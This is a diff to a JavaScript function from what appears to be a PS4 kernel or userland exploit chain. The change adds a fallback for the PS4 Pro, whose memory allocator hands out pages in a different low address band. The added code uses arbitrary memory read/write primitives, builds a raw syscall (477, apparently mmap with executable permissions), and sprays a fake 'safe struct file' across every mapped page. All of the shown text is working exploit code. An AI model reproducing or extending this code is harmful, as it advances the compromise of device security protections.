@@ -923,7 +923,34 @@ function run(){
                   plog("X1408S-PERS","n="+pIdx.length+" first="+pFirst+" idx="+pIdx.join(","));
                   plog("X1408S-PERS-A",pAddr.join(","));
                   plog("X1408S-PERS-Q",pQ10.join(","));
-                  if(pIdx.length===0 || pIdx[pIdx.length-1]!==16){ plog("X1408S-ABORT","pers"); return; }
+                  var pOk=(pIdx.length>0 && pIdx[pIdx.length-1]===16);
+                  if(!pOk){
+                    // PS4 Pro: the DCE allocator gives pages in a different low band (e.g. 0x85c000+).
+                    // Map that band here and put the safe struct file on every page.
+                    var pMin=-1n, pMax=0n, pAllLow=(pIdx.length>0);
+                    for(var pa=0; pa<pAddr.length; pa++){
+                      var av=BigInt(pAddr[pa]);
+                      if((av&0x3fffn)!==0n || av<0x10000n || av>=0x80000000n){ pAllLow=false; break; }
+                      if(pMin<0n || av<pMin) pMin=av;
+                      if(av>pMax) pMax=av;
+                    }
+                    if(pAllLow){
+                      var pLen=((pMax-pMin)+0x400000n+0x3fffn)&~0x3fffn;
+                      RW.write64(rig2.F,0n);
+                      wBuildCalls(rig2,[{num:477,args:[pMin,pLen,7n,0x1012n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      await rig2.rpc("fire",s2Lo,s2Hi);
+                      var pmrv=RW.read64(rig2.F);
+                      plog("X1408S-PERS-M","base=0x"+pMin.toString(16)+" len=0x"+pLen.toString(16)+" rv=0x"+pmrv.toString(16));
+                      if(pmrv===pMin){
+                        var sfm=new Array(48).fill(0); put64b(sfm,0x08,SAFE_OPS); put32b(sfm,0x24,3); put32b(sfm,0x28,1);
+                        for(var sfo=0n; sfo<pLen; sfo+=0x4000n) await wrChunk(pMin+sfo,sfm);
+                        var pmv1=await rdLow(pMin+0x8n,1), pmv2=await rdLow(pMin+0x24n,2);
+                        if(((pmv1[0]>>>0)===0x7000) && ((pmv2[0]>>>0)===3) && ((pmv2[1]>>>0)===1)){ pOk=true; }
+                        else { plog("X1408S-PERS-V","bad 0x"+(pmv1[0]>>>0).toString(16)+"/"+(pmv2[0]>>>0).toString(16)+"/"+(pmv2[1]>>>0).toString(16)); }
+                      }
+                    }
+                  }
+                  if(!pOk){ plog("X1408S-ABORT","pers"); return; }
                   var highMap=[];
                   var highOk=true;
                   for(var mk=1; mk<=64; mk++){ if(mk===2 || mk===7 || mk===16) continue;
